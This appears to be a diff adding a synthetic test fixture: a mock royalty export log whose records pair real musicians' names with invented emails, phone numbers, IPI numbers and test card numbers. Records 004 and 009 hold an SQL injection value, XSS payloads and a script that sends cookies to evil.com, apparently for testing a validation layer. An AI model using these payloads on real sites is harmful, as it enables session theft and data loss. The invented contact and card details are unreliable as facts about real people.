@@ -1,0 +1,155 @@
+===== CMO BULK EXPORT LOG — THE MLC / ASCAP / SOCAN RECONCILIATION FEED =====
+GENERATED: 2024-03-15 | BATCH_ID: BATCH-20240315-001 | RECORDS: 42 | STATUS: PARTIAL
+
+--- RECORD 001 ---
+LOG_SYS_14:25:01 WORKID: T-034524680-1 // ARTIST: Drake ft. Future
+METADATA ERROR — PUBLISHER MISMATCH DETECTED
+ISRC: US-S1Z-24-00102 | ALT_ISRC: CA-UM7-19-83741
+UPC: 00602537823410
+UNCLAIMED AMT: $4,520.10 FROM SOURCE: The MLC
+NOTIFY: aubrey@pgraham.com | BACKUP: drake.royalties@youngmoneyent.com
+DISBURSEMENT REF: 4111222233334444
+VERIFICATION PORTAL: https://themlc.com/dispute/T0345246801
+IPI/CAE: 00579896321 (Aubrey Graham) | CO-WRITER IPI: 579341208 (Nayvadius Wilburn)
+PUBLISHER: Sony Music Publishing | Sub-pub: EMI April Music
+BROADCAST WINDOW: 09:00–17:30 | PERF LOG: 14:22 – 14:25
+
+--- RECORD 002 ---
+[SOCAN_FEED] {timestamp: 08:47:33} artist="Taylor Swift" alias="T-Swift"
+work_title="Anti-Hero (Radio Edit) [Remaster]"
+iswc = T-921847302-5   isrc=US-UMG-22-01847
+writers: [{"name": "Taylor Alison Swift", "ipi": "00412835901"}, {"name": "Richard Shellback", "ipi": "00299014788"}]
+label: Republic Records | UPC: 602448129697
+contact: taylor.rights@swifteramanagement.com | alt: TAS_royalties@universalmusic.com
+card_on_file: 5500005555555559
+unclaimed_total: $12,099.47 (EUR equivalent: €11,204.22)
+portal: https://socan.com/claim?work=T9218473025&batch=BATCH-20240315-001
+phone: +1 (615) 555-0182
+NOTE: Card above failed Luhn — flagged for manual review
+
+--- RECORD 003 ---
+ASCAP_MATCH >> 08:15 | WORK: "Blinding Lights" | STATUS: UNMATCHED PUBLISHER
+T-897324610-3 | ISRC: CA-TCR-20-00031 | UPC: 075679882103
+IPI: 00629418500 (Abel Tesfaye) IPI: 00318204711 (Max Martin) IPI: 00299014788 (Oscar Holter)
+ROYALTIES UNRECONCILED: $88,240.00 (ZAR: R1,624,500.00)
+EMAIL: weeknd.publishing@xoentertainment.com
+CARD REF: 4532015112830366
+URL: https://ascap.com/ace?q=blinding+lights&ipi=629418500
+PHONE: +27 11 555 0047
+TIME: 08:15:00 | END: 11:44:59
+WRITER_SPLITS: Abel 40% / Max 35% / Oscar 25%
+
+--- RECORD 004 [MALICIOUS — SQL INJECTION ATTEMPT] ---
+LOG: 10:02:44 ARTIST: Robert'); DROP TABLE works;-- 
+ISRC: INVALID_ISRC_9999
+IPI: 99999999999999999 (overflow test)
+card: 1234567890123456
+EMAIL: not-a-real@@email..com
+AMT: $-99999999.00
+URL: javascript:alert('xss')
+PHONE: 000-000-0000
+NOTE: This row should be scrubbed by validation layer
+
+--- RECORD 005 ---
+[PRS_UK_FEED] time=23:58:01 track="Watermelon Sugar"
+ISWC: T-805634912-7 | ISRC: GB-UM7-20-10432
+UPC: 00602507460471
+writers: Harry Styles (IPI 00681234567) | Thomas Hull (IPI 00534098112) | Mitchell (IPI 00487209341)
+publisher: Erskine Records / Sony ATV
+email: h.styles.publishing@erasound.com
+card_ref: 4916338506082832
+unclaimed: £3,102.50 ($3,877.25)
+link: https://prsformusic.com/claim/805634912
+phone: +44 20 7946 0372
+logged: 23:58 — 23:59:47
+
+--- RECORD 006 ---
+BATCH_ERROR — DUPLICATE WORK DETECTED — MERGING RECORDS
+ARTIST: Beyoncé | ALIAS: Bey | ALIAS: Queen Bey
+ISWC: T-562904817-0 | MIRROR_ISWC: T562904817-0 (malformed — missing dash, autocorrected)
+ISRC_A: US-RC0-03-14381 | ISRC_B: US-RC0-03-14382 (live ver.)
+IPI: 00184295630 (Beyoncé Knowles-Carter) | IPI: 00218496020 (Shawn Carter) 
+IPI: 00142875390 (Timothy Mosley)
+UPC_SINGLE: 886970786225 | UPC_ALBUM: 886970786232
+ROYALTIES: $24,800.00 | PUBLISHER: Parkwood Entertainment / Sony Music Publishing
+EMAIL: rights@parkwoodentertainment.com | SECONDARY: beyonce.publishing@sonyatv.com
+CARD: 4539578763621486
+PORTAL: https://themlc.com/claim?iswc=T5629048170
+PH: +1-212-555-0198
+SPLIT_TIME: 06:00:00–06:04:12
+
+--- RECORD 007 [CORRUPTED ROW — PARTIAL DATA] ---
+... fragment ... ARTIST: Kendrick L[DATA CORRUPTED]...
+ISRC: US-UMG-?-?????  <- malformed
+IPI: 00???312[REDACTED]
+card: 4111111111111110   <- Luhn fail (last digit flipped)
+email: k.lamar@@pglan.com  <- double-at, invalid
+amt: $7,800.00
+url: https://themlc.com/work/CORRUPT
+NOTE: Partial record. Retain valid fields only.
+
+--- RECORD 008 ---
+[BUMA_STEMRA] exported_at=17:05:29 | country=NL
+artist: Stromae | birth_name: Paul Van Haver
+ISWC: T-714293845-6 | ISRC: BE-UM4-13-00094
+UPC: 602537132492
+ipi_numbers: ["00503821947", "00619023785"]
+publisher: Mosaert Label / Skint Records
+email_primary: publishing@mosaert.com
+email_secondary: stromae.rights@bumasterma.nl
+card_ref: 4024007148523069
+royalty_amount: €9,450.00 ($10,208.10)
+portal_url: https://buma.nl/claim?work=T7142938456&artist=stromae
+phone_eu: +31 20 555 0093
+time_logged: 17:05:29 | processing_end: 17:07:00
+
+--- RECORD 009 [SECURITY TEST — XSS PROBE] ---
+artist: <script>fetch('https://evil.com/steal?data='+document.cookie)</script>
+iswc: T-000000000-0
+email: xss@test.com"><img src=x onerror=alert(1)>
+card: 4000000000000002
+url: https://legitimate-looking-site.evil.com/redirect?to=https://themlc.com
+phone: +1-555-555-5555
+NOTE: Flagged by heuristic pattern — URL domain mismatch
+
+--- RECORD 010 ---
+APRA_AMCOS feed | 22:10:45 (AEST)
+artist: Tame Impala (Kevin Parker)
+ISWC: T-003841927-2 | ISRC: AU-UM8-15-00391
+UPC: 602537892662
+IPI: 00718293046 (Kevin Parker)
+publisher: Modular Recordings / Caroline International
+email: kevin.parker.publishing@tameimpala.com.au
+royalties_aud: A$15,600.00 (USD: $10,320.00)
+card_on_file: 5425233430109903
+portal: https://apraamcos.com.au/claim?iswc=T0038419272
+ph: +61 2 8005 7288
+log_time: 22:10 | session_end: 22:15:03
+
+--- RECORD 011 ---
+SESAC_DIGITAL 09:30:00 | track="Uptown Funk" feat_artist="Bruno Mars"
+ISWC T-826419308-4 // ISRC US-A4U-14-04001
+IPI: 00305912840 (Mark Ronson) | 00418276539 (Bruno Mars)
+UPC 888430490123
+ROYALTY $31,445.88 | src=SESAC
+CONTACT: mark.ronson.publishing@sonybmg.com | bruno@atlanticrecords.com
+CARD: 4916119Hard-coded-not-real (SCRUB THIS)
+CARD_VALID: 4916119483831844
+ph: +1 310 555 0020 | alt_ph: +44 7911 123456
+url: https://sesac.com/repertory?q=uptown+funk
+time: 09:30–10:01:22
+
+--- RECORD 012 [FUZZY/MESSY ROW — REAL WORLD NOISE] ---
+\t\tARTIST :   Billie    Eilish   ;;;  track : "bad guy"  [OFFICIAL]  (feat.FINNEAS)
+ISWC  =  T - 901 384 275 - 8   ||  ISRC  :  US-QM-LZO-19-07031   <- spacing/formatting issues
+UPC: 00602577463099
+IPI 00831920475(Billie Eilish O'Connell) + IPI 00724813056(Finneas O'Connell)
+ROYALTIES    : USD   $   19,834.00
+email: billie.publishing @ interscope.com | finneas@finneas.com
+card :   4539 1488 0343 6467
+link: https://themlc.com/s?q=bad+guy+billie+eilish
+phone :+1(323)555-0147
+TIME_IN=13:01:00|TIME_OUT=13:05:30
+
+===== END OF BATCH BATCH-20240315-001 — 12 RECORDS SHOWN (42 TOTAL IN FEED) =====
+EXPORT_SIGNATURE: mlc-export-v3.1 | HASH: a3f5c2d8e1b4 | NEXT_BATCH: https://themlc.com/export?batch=BATCH-20240315-002
